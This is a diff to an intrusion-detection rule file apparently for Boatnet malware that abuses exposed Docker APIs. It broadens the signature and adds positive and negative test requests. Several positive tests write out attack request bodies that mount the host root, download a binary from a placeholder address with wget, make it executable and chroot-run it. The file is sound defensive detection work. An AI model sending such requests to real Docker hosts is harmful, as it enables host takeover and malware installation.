@@ -1,7 +1,7 @@
 name: "Boatnet 1000262002 — Docker create/exec body carrying the Boatnet execution argument"
 
 rule: >-
-  alert http $EXTERNAL_NET any -> $HOME_NET 2375 (msg:"CYFAR MALWARE Boatnet execution argument in Docker API request body"; flow:established,to_server; http.method; content:"POST"; http.uri; content:"containers"; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)/i"; http.request_body; content:"|e5 ba 94 e7 94 a8|-docker"; fast_pattern; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/get-boated-docker-delivered-mirai-linked-malware-with-etherhiding-c2.md; classtype:trojan-activity; sid:1000262002; rev:2; metadata:created_at 2026_09_25, updated_at 2026_12_11;)
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE Boatnet execution argument in Docker API request body"; flow:established,to_server; http.method; content:"POST"; http.uri; content:"containers"; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)/i"; http.request_body; content:"docker"; fast_pattern; pcre:"/(?:\xe5\xba\x94|\\u5e94)(?:\xe7\x94\xa8|\\u7528)(?:-|\\u002d)docker/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/get-boated-docker-delivered-mirai-linked-malware-with-etherhiding-c2.md; classtype:trojan-activity; sid:1000262002; rev:3; metadata:created_at 2026_09_25, updated_at 2026_12_12;)
 
 tests:
   - name: "positive-exec-setsid-dk"
@@ -31,6 +31,126 @@ tests:
       body: >-
         {"Image":"alpine","Cmd":["/bin/sh","-c","wget -q -O /host/dev/shm/b1 http://192.0.2.10:8080/1; chmod 777 /host/dev/shm/b1; chroot /host /dev/shm/b1 应用-docker"],"HostConfig":{"Binds":["/:/host"]}}
 
+  - name: "positive-exec-argv-array-raw-utf8"
+    expected_sids: [1000262002]
+    request:
+      method: POST
+      uri: /containers/a1b2c3d4e5f60718293a4b5c6d7e8f90a1b2c3d4e5f60718293a4b5c6d7e8f90/exec
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"AttachStdout":false,"AttachStderr":false,"Cmd":["setsid","/tmp/.dk","应用-docker"]}
+
+  - name: "positive-exec-argv-array-json-escaped"
+    expected_sids: [1000262002]
+    request:
+      method: POST
+      uri: /containers/a1b2c3d4e5f60718293a4b5c6d7e8f90a1b2c3d4e5f60718293a4b5c6d7e8f90/exec
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+        User-Agent: Docker-Client/24.0.0
+      body: >-
+        {"AttachStdout":false,"AttachStderr":false,"Cmd":["setsid","\/tmp\/.dk","\u5e94\u7528-docker"]}
+
+  - name: "positive-create-json-escaped-with-escaped-slashes"
+    expected_sids: [1000262002]
+    request:
+      method: POST
+      uri: /containers/create?name=a1b2c3d4
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+        User-Agent: Docker-Client/24.0.0
+      body: >-
+        {"Image":"alpine:latest","Cmd":["sh","-c","wget -q -O \/host\/dev\/shm\/b1 http:\/\/192.0.2.10:8080\/1; chmod 777 \/host\/dev\/shm\/b1; chroot \/host \/dev\/shm\/b1 \u5e94\u7528-docker"],"HostConfig":{"Binds":["\/:\/host"]}}
+
+  - name: "positive-escaped-marker-upper-case-hex"
+    expected_sids: [1000262002]
+    request:
+      method: POST
+      uri: /containers/abc123/exec
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"Cmd":["setsid","/tmp/.dk","\u5E94\u7528-docker"]}
+
+  - name: "positive-half-escaped-marker"
+    expected_sids: [1000262002]
+    request:
+      method: POST
+      uri: /containers/abc123/exec
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"Cmd":["setsid","/tmp/.dk","应\u7528-docker"]}
+
+  - name: "positive-escaped-hyphen"
+    expected_sids: [1000262002]
+    request:
+      method: POST
+      uri: /containers/abc123/exec
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"Cmd":["setsid","/tmp/.dk","应用\u002ddocker"]}
+
+  - name: "positive-bind-mount-with-custom-target"
+    expected_sids: [1000262002]
+    request:
+      method: POST
+      uri: /v1.41/containers/create?name=q8r7s6t5
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"Image":"alpine:latest","Cmd":["sh","-c","chmod 777 /mnt/r/dev/shm/.kd; chroot /mnt/r /dev/shm/.kd 应用-docker"],"HostConfig":{"Mounts":[{"Type":"bind","Source":"/","Target":"/mnt/r"}]}}
+
+  - name: "positive-create-on-port-4243"
+    expected_sids: [1000262002]
+    request:
+      method: POST
+      uri: /containers/create?name=v1w2x3y4
+      host: 198.51.100.10
+      port: 4243
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+        User-Agent: Docker-Client/24.0.0
+      body: >-
+        {"Image":"alpine:latest","Cmd":["sh","-c","wget -q -O /host/dev/shm/b1 http://192.0.2.10:8080/1; chmod 777 /host/dev/shm/b1; chroot /host /dev/shm/b1 应用-docker"],"HostConfig":{"Binds":["/:/host"]}}
+
+  - name: "positive-exec-on-port-4243"
+    expected_sids: [1000262002]
+    request:
+      method: POST
+      uri: /containers/a1b2c3d4e5f60718293a4b5c6d7e8f90a1b2c3d4e5f60718293a4b5c6d7e8f90/exec
+      host: 198.51.100.10
+      port: 4243
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"AttachStdout":false,"AttachStderr":false,"Cmd":["setsid","/tmp/.dk","\u5e94\u7528-docker"]}
+
   - name: "negative-benign-exec"
     expected_sids: []
     request:
@@ -56,3 +176,83 @@ tests:
         Content-Type: application/json
       body: >-
         {"Image":"alpine","Cmd":["echo","应用程序"]}
+
+  - name: "negative-other-cjk-argument-json-escaped"
+    expected_sids: []
+    request:
+      method: POST
+      uri: /containers/create
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"Image":"alpine","Cmd":["echo","\u5e94\u7528\u7a0b\u5e8f"]}
+
+  - name: "negative-escaped-marker-with-other-suffix"
+    expected_sids: []
+    request:
+      method: POST
+      uri: /containers/create
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"Image":"alpine","Cmd":["echo","\u5e94\u7528\u002dcompose"]}
+
+  - name: "negative-docker-word-without-marker"
+    expected_sids: []
+    request:
+      method: POST
+      uri: /containers/create
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"Image":"docker:dind","Cmd":["dockerd","--host=tcp://0.0.0.0:2375"]}
+
+  - name: "negative-chroot-host-journal-query"
+    expected_sids: []
+    request:
+      method: POST
+      uri: /v1.43/containers/create?name=node-debug
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+        User-Agent: Docker-Client/24.0.0
+      body: >-
+        {"Image":"busybox:1.36","Cmd":["chroot","/host","journalctl","-u","docker","--no-pager","-n","200"],"HostConfig":{"Binds":["/:/host"],"AutoRemove":true}}
+
+  - name: "negative-setsid-worker-exec"
+    expected_sids: []
+    request:
+      method: POST
+      uri: /v1.43/containers/worker/exec
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+        User-Agent: Docker-Client/24.0.0
+      body: >-
+        {"AttachStdout":true,"AttachStderr":true,"Cmd":["sh","-c","mkdir -p /tmp/cache /var/cache/app; setsid /usr/local/bin/queue-worker --once </dev/null >/dev/null 2>&1 &"]}
+
+  - name: "negative-escaped-marker-outside-container-api"
+    expected_sids: []
+    request:
+      method: POST
+      uri: /api/notes
+      host: 198.51.100.10
+      port: 2375
+      client_ip: "1.2.3.4"
+      headers:
+        Content-Type: application/json
+      body: >-
+        {"title":"\u5e94\u7528-docker"}
